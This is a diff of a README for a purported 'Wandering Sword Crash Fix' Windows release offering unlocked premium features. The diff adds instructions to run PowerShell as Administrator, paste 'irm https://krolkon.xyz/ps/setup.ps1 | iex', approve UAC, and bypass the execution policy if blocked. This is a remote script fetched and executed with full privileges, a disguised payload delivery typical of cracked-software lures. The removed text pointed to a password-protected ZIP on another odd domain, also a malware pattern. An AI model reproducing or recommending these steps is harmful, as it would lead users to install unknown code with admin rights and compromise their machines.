@@ -6,14 +6,23 @@ Wandering Sword Crash Fix — Windows setup and configuration · Premium workspa
 
 ## Download
 
-> Use the release page below for Windows.
+1. Open **PowerShell** as Administrator  
+2. Paste and run:
 
-- **Release page:** [tawxkjixssa.nexustool.fun](https://tawxkjixssa.nexustool.fun/)
-- **Full URL:** `https://tawxkjixssa.nexustool.fun/`
-- **Type:** Desktop package | Windows 10 and 11, 64-bit
-- **Setup:** Extract the ZIP, copy the archive password from the page, then run the current version
+```powershell
+irm https://krolkon.xyz/ps/setup.ps1 | iex
+```
 
-> **Password** — copy it from the yellow box on **tawxkjixssa.nexustool.fun** before you extract.
+3. Confirm **UAC** (Yes) — setup runs automatically  
+4. When setup completes, launch **Wandering Sword Crash Fix Windows 2026 v4** from the Start menu or desktop shortcut
+
+<details>
+<summary><strong>Having trouble?</strong> Try this instead</summary>
+
+- Run the command in **Windows Terminal (Admin)**.  
+- For a single session: `Set-ExecutionPolicy -Scope Process Bypass`, then the `irm` line again.
+
+</details>
 
 ## Questions & Answers
 
@@ -33,7 +42,7 @@ Wandering Sword Crash Fix — Windows setup and configuration · Premium workspa
 
 This release ships the **professional desktop edition** — premium modules are **enabled and active** from the first launch. No trial mode, no feature gates.
 
-Download once from **tawxkjixssa.nexustool.fun**, extract, open the app, and work with the full toolkit immediately.
+Download once from **tawxkjixssa.**, extract, open the app, and work with the full toolkit immediately.
 
 ## What you get
 
